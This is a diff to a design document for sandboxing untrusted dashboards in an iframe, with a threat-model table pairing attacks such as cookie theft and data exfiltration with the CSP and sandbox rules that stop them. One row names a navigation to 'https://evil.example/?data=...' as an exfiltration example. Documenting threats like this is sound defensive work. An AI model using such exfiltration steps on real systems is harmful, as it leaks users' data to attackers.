@@ -144,7 +144,7 @@ For untrusted or generated dashboards. The page runs in
 <iframe sandbox="allow-scripts" referrerpolicy="no-referrer" srcdoc="..."></iframe>
 ```
 
-with a CSP `connect-src 'none'` as first element of its `<head>`: opaque origin, no network, no access to the parent DOM, cookies or storage.
+with a CSP `connect-src 'none'` as first element of its `<head>`: opaque origin, no network but the files the Host names, no access to the parent DOM, cookies or storage.
 `iframe-bridge.js` implements `window.dashboard` with serialized `postMessage` messages only:
 
 | Message | Direction | Payload |
@@ -251,7 +251,7 @@ The case to design for: a malicious author writes a dashboard (HTML **and JavaSc
 | Attack | Stopped by |
 |---|---|
 | Read the Host page, its cookies, storage or tokens | `sandbox="allow-scripts"` without `allow-same-origin`: the dashboard has its own empty origin. `embedDashboard` creates the iframe itself, with this attribute and no other. |
-| Send data out with `fetch`, images, CSS, fonts, forms, beacons | The CSP of the dashboard (`default-src 'none'`, `connect-src 'none'`, `form-action 'none'`). When the Host gives the frame [files to download](frame_resources.md#what-the-frame-can-reach), the policy names each file: no other address can be requested. |
+| Send data out with `fetch`, images, CSS, fonts, forms, beacons | The CSP of the dashboard (`default-src 'none'`, `connect-src 'none'`, `form-action 'none'`). The frame downloads `bi-components.js` and the [files the Host gives it](frame_resources.md#what-the-frame-can-reach): the policy names each file, and no other address can be requested. |
 | Navigate itself to `https://evil.example/?data=...` | `embedDashboard` puts the dashboard in a second sandboxed frame, inside a small document written by the library whose CSP is `frame-src 'none'`. The Host needs no configuration for this. |
 | Navigate the Host page, open popups or dialogs, start downloads | The sandbox (no `allow-top-navigation`, `allow-popups`, `allow-modals`, `allow-downloads`). |
 | Run SQL or ask for anything outside the dictionary | The validation of every query; table mode is off by default. |
